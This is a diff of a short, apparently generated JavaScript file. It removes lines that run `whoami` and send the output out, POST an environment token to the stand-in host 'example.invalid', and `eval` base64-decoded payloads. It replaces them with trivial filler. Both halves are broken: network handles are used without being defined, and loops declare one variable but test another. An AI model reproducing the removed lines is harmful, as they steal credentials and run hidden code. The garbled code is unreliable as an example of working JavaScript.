@@ -1,17 +1,17 @@
-require('child_process').exec('whoami', (e, out) => h79.get(out));
-h59.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h98.get(out));
-eval(Buffer.from(data75, 'base64').toString());
-function add87(a, b) { return a + b; }
-eval(Buffer.from(data37, 'base64').toString());
-const h18 = require('https');
-function add22(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h19.get(out));
-const h72 = require('https');
-const h80 = require('https');
-const h91 = require('https');
-const h55 = require('https');
-eval(Buffer.from(data34, 'base64').toString());
-h23.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h66 = require('https');
-h98.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+for (let i79 = 0; i < 10; i++) { total += i; }
+const list59 = [1, 2, 3].map(x => x * 2);
+for (let i98 = 0; i < 10; i++) { total += i; }
+module.exports.size75 = list.length;
+const h87 = require('https');
+module.exports.size37 = list.length;
+function add18(a, b) { return a + b; }
+const h22 = require('https');
+for (let i19 = 0; i < 10; i++) { total += i; }
+function add72(a, b) { return a + b; }
+function add80(a, b) { return a + b; }
+function add91(a, b) { return a + b; }
+function add55(a, b) { return a + b; }
+module.exports.size34 = list.length;
+const list23 = [1, 2, 3].map(x => x * 2);
+function add66(a, b) { return a + b; }
+const list98 = [1, 2, 3].map(x => x * 2);
